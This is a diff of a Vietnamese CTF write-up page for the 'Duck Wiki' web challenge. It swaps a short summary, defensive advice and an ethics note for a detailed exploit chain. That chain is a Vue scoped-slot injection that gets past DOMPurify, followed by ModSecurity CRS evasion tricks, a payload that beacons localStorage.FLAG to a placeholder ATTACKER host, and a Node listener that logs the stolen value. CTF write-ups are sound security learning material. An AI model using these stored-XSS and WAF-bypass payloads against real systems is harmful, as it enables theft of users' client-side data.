@@ -5,73 +5,134 @@
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <meta name="theme-color" content="#090b0b">
   <title>Duck Wiki | Hoang Ngoc Lam</title>
-  <meta name="description" content="Stored XSS trong Wiki.js qua Vue scoped-slot SSTI, kết hợp ModSecurity CRS bypass để lấy dữ liệu localStorage của bot.">
+  <meta name="description" content="Vue scoped-slot injection vượt DOMPurify và ModSecurity CRS, sau đó beacon localStorage.FLAG từ bot.">
   <link rel="stylesheet" href="../../../static/css/writeup.css">
 </head>
 <body>
   <div class="noise" aria-hidden="true"></div>
   <header class="article-header">
     <a class="brand" href="../../../">HL<span>//</span>SEC</a>
-    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+    <a class="back-link" href="../../../events/">← Danh mục cuộc thi</a>
   </header>
   <main>
     <section class="article-hero">
       <div class="article-kicker"><span>V1T CTF 2026</span><span>Web</span></div>
       <h1>Duck Wiki</h1>
-      <p class="article-summary">Stored XSS trong Wiki.js qua Vue scoped-slot SSTI, kết hợp ModSecurity CRS bypass để lấy dữ liệu localStorage của bot.</p>
+      <p class="article-summary">Vue scoped-slot injection vượt DOMPurify và ModSecurity CRS, sau đó beacon localStorage.FLAG từ bot.</p>
       <div class="article-meta">
         <span>2026-06-28</span>
-        <span>7 phút</span>
         <span>Hard</span>
-        <span>Tài liệu nhóm</span>
       </div>
       <div class="skill-tags"><span>Stored XSS</span><span>Vue SSTI</span><span>CSP/WAF bypass</span><span>Bot</span></div>
     </section>
-    <div class="source-note"><strong>Ghi nhận tác giả gốc:</strong> tungdlm99. Đây là tài liệu nhóm được biên tập lại bằng tiếng Việt; hồ sơ không nhận quyền tác giả thay cho nguồn gốc.</div>
     <div class="article-layout">
-      <article class="writeup-body"><blockquote>
-<p><strong>Ghi nhận nguồn:</strong> bài gốc trong kho tư liệu mang tác giả <code>tungdlm99</code>. Bản tiếng Việt này là phần biên tập tóm lược cho kho kiến thức của đội.</p>
-</blockquote>
-<h2 id="pham-vi-va-muc-tieu">Phạm vi và mục tiêu</h2>
-<p>Challenge yêu cầu tạo nội dung wiki được bot đặc quyền truy cập và lấy dữ liệu lưu trong <code>localStorage</code>. Bề mặt chính là pipeline Markdown → HTML sanitizer → Vue runtime template.</p>
-<h2 id="tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</h2>
-<pre><code class="language-text">Nội dung wiki do người dùng kiểm soát
-  → DOMPurify giữ lại cấu trúc Vue nguy hiểm
-  → scoped-slot destructuring default tạo expression primitive
-  → incremental ModSecurity CRS bypass
-  → JavaScript chạy trong origin của bot
-  → exfiltrate localStorage flag
+      <article class="writeup-body"><h2 id="tom-tat-exploit-chain">Tóm tắt exploit chain</h2>
+<pre><code class="language-text">Attacker HTML
+  -&gt; DOMPurify giữ tabset + v-slot:content
+  -&gt; Vue 2 runtime compiler biên dịch scoped-slot binding
+  -&gt; destructuring default thực thi JavaScript
+  -&gt; payload không bị CRS chặn
+  -&gt; bot mở trang dưới app origin
+  -&gt; localStorage.FLAG được beacon ra ngoài
 </code></pre>
-<h2 id="phan-tich-ky-thuat">Phân tích kỹ thuật</h2>
-<p>DOMPurify xử lý HTML nhưng không hiểu toàn bộ ngữ nghĩa của Vue template. Một cấu trúc vô hại ở tầng HTML có thể trở thành biểu thức thực thi khi Vue compile lại. Primitive quan trọng nằm ở giá trị mặc định trong destructuring của scoped slot.</p>
-<p>Payload cuối phải vượt qua thêm ModSecurity CRS. Thay vì tìm một chuỗi “ma thuật”, quá trình hiệu quả là thu nhỏ biểu thức, xác định token nào kích hoạt rule, rồi xây lại payload theo từng phần. Việc tách sanitizer bypass khỏi WAF bypass giúp xác định đúng lớp đang chặn.</p>
-<h2 id="tac-dong">Tác động</h2>
-<ul>
-<li>Stored XSS trong origin tin cậy.</li>
-<li>Đọc dữ liệu phía client của tài khoản bot.</li>
-<li>Biến bot review thành kênh thực thi đặc quyền.</li>
-</ul>
-<h2 id="khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</h2>
-<ul>
-<li>Không compile template Vue từ nội dung người dùng.</li>
-<li>Dùng renderer tĩnh và allowlist tag/attribute theo ngữ cảnh.</li>
-<li>Không lưu secret trong <code>localStorage</code>.</li>
-<li>Cô lập bot bằng origin và tài khoản không chứa dữ liệu nhạy cảm.</li>
-</ul>
-<h2 id="bai-hoc">Bài học</h2>
-<p>Sanitizer chỉ an toàn trong đúng ngữ cảnh mà nó hiểu. Khi output được chuyển sang một interpreter khác, phải threat-model lại từ đầu.</p>
+<h2 id="be-mat-tan-cong">Bề mặt tấn công</h2>
+<p>Challenge gồm Wiki.js v2, proxy OWASP ModSecurity CRS 4.27 ở Paranoia Level 1 và Puppeteer bot. Bot đăng nhập bằng account assistant, đặt flag vào <code>localStorage.FLAG</code> của origin app, tạo page từ input <code>html</code>, rồi tự mở page đó.</p>
+<p>Flag không nằm trong response public hay database có thể truy cập. Điều kiện thắng là thực thi JavaScript cùng origin với bot và gửi giá trị localStorage ra listener.</p>
+<h2 id="1-vi-sao-dompurify-khong-du">1. Vì sao DOMPurify không đủ</h2>
+<p>Wiki.js dùng Vue 2 full build, tức runtime compiler vẫn hoạt động. Lớp sanitizer cho phép component tabs hợp lệ:</p>
+<pre><code class="language-text">ADD_TAGS: [tabset, template]
+ADD_ATTR: [v-pre, v-slot:tabs, v-slot:content, target]
+</code></pre>
+<p>DOMPurify chỉ đánh giá cây DOM. Sau đó Vue lại biên dịch directive được allowlist thành expression JavaScript. Vì vậy HTML sạch theo DOMPurify vẫn chưa chắc an toàn theo ngữ nghĩa Vue.</p>
+<h2 id="2-primitive-scoped-slot-destructuring-default">2. Primitive: scoped-slot destructuring default</h2>
+<p>Payload tối thiểu có hình dạng:</p>
+<pre><code class="language-html">&lt;tabset&gt;
+  &lt;template v-slot:content=&quot;{x=EVIL}&quot;&gt;&lt;/template&gt;
+&lt;/tabset&gt;
+</code></pre>
+<p><code>tabset</code> gọi content slot với object rỗng <code>{}</code>. Vue biên dịch binding gần tương đương:</p>
+<pre><code class="language-js">function ({ x = EVIL }) {
+  /* render slot */
+}
+</code></pre>
+<p>Vì object không có key <code>x</code>, default expression <code>EVIL</code> được đánh giá. Đây là lý do phải dùng object destructuring:</p>
+<table>
+<thead>
+<tr>
+<th>Binding</th>
+<th>Kết quả</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>{x=EVIL}</code></td>
+<td>thực thi vì <code>x</code> thiếu trong <code>{}</code></td>
+</tr>
+<tr>
+<td><code>props=EVIL</code></td>
+<td>không thực thi vì function luôn nhận argument <code>{}</code></td>
+</tr>
+<tr>
+<td><code>[x=EVIL]</code></td>
+<td>lỗi kiểu dữ liệu vì props là object, không phải iterable</td>
+</tr>
+</tbody></table>
+<h2 id="3-xay-payload-exfiltration">3. Xây payload exfiltration</h2>
+<p>Payload trực tiếp dùng <code>fetch()</code> hoặc quoted <code>https://</code> bị CRS nhận diện. Payload cuối dùng image GET, URL protocol-relative và string concat:</p>
+<pre><code class="language-html">&lt;tabset&gt;&lt;template v-slot:content=&quot;{x=new Image().src=&amp;#96;//ATTACKER/img/&amp;#96;+encodeURIComponent(localStorage.FLAG)},z&quot;&gt;&lt;/template&gt;&lt;/tabset&gt;
+</code></pre>
+<p>Các thay đổi có mục đích rõ ràng:</p>
+<table>
+<thead>
+<tr>
+<th>Dấu hiệu WAF</th>
+<th>Cách giữ nguyên hành vi</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>fetch(</code>, <code>eval(</code>…</td>
+<td>gán <code>new Image().src</code>, không gọi tên hàm bị match</td>
+</tr>
+<tr>
+<td>template interpolation <code>&#36;{...}</code></td>
+<td>nối chuỗi bằng <code>+</code></td>
+</tr>
+<tr>
+<td>quoted URL có <code>://</code></td>
+<td>dùng template string và URL dạng <code>//host/path</code></td>
+</tr>
+<tr>
+<td>dấu <code>}</code> sát quote</td>
+<td>thêm param <code>,z</code> sau destructuring object</td>
+</tr>
+</tbody></table>
+<p><code>z</code> không có default và không tác động tới execution. Nó chỉ làm payload không trúng rule phân tích chuỗi.</p>
+<h2 id="4-listener-va-bang-chung-bot-execution">4. Listener và bằng chứng bot execution</h2>
+<p>Listener chỉ cần log request path:</p>
+<pre><code class="language-js">import http from &quot;node:http&quot;;
+
+http.createServer((req, res) =&gt; {
+  res.writeHead(200, {&quot;content-type&quot;: &quot;image/gif&quot;});
+  res.end(Buffer.from(&quot;R0lGODlhAQABAAAAACw=&quot;, &quot;base64&quot;));
+
+  const match = req.url.match(/^\/img\/(.+)$/);
+  if (match) console.log(decodeURIComponent(match[1]));
+}).listen(8000);
+</code></pre>
+<p>Thay <code>ATTACKER</code> trong payload bằng host listener có thể truy cập từ bot, submit qua form report, rồi chờ bot mở page. Request được ghi nhận:</p>
+<pre><code class="language-text">GET /img/v1t%7Bsm4rty_w1k1_duck%7D HTTP/1.1
+</code></pre>
+<p>Giải mã path URL cho kết quả flag. Request này là bằng chứng phân biệt với test local: nó xuất phát từ browser bot, mang localStorage của origin challenge.</p>
+<h2 id="flag">Flag</h2>
+<pre><code class="language-text">v1t{sm4rty_w1k1_duck}
+</code></pre>
 </article>
       <nav class="article-toc" aria-label="Mục lục">
     <p class="toc-eyebrow">Mục lục bài viết</p>
     <ol>
-      <li class="toc-level-2"><a href="#pham-vi-va-muc-tieu">Phạm vi và mục tiêu</a></li><li class="toc-level-2"><a href="#tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</a></li><li class="toc-level-2"><a href="#phan-tich-ky-thuat">Phân tích kỹ thuật</a></li><li class="toc-level-2"><a href="#tac-dong">Tác động</a></li><li class="toc-level-2"><a href="#khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</a></li><li class="toc-level-2"><a href="#bai-hoc">Bài học</a></li>
+      <li class="toc-level-2"><a href="#tom-tat-exploit-chain">Tóm tắt exploit chain</a></li><li class="toc-level-2"><a href="#be-mat-tan-cong">Bề mặt tấn công</a></li><li class="toc-level-2"><a href="#1-vi-sao-dompurify-khong-du">1. Vì sao DOMPurify không đủ</a></li><li class="toc-level-2"><a href="#2-primitive-scoped-slot-destructuring-default">2. Primitive: scoped-slot destructuring default</a></li><li class="toc-level-2"><a href="#3-xay-payload-exfiltration">3. Xây payload exfiltration</a></li><li class="toc-level-2"><a href="#4-listener-va-bang-chung-bot-execution">4. Listener và bằng chứng bot execution</a></li><li class="toc-level-2"><a href="#flag">Flag</a></li>
     </ol>
   </nav>
     </div>
-    <aside class="scope-note">
-      <strong>Phạm vi đạo đức.</strong>
-      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
-    </aside>
   </main>
   <footer>
     <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
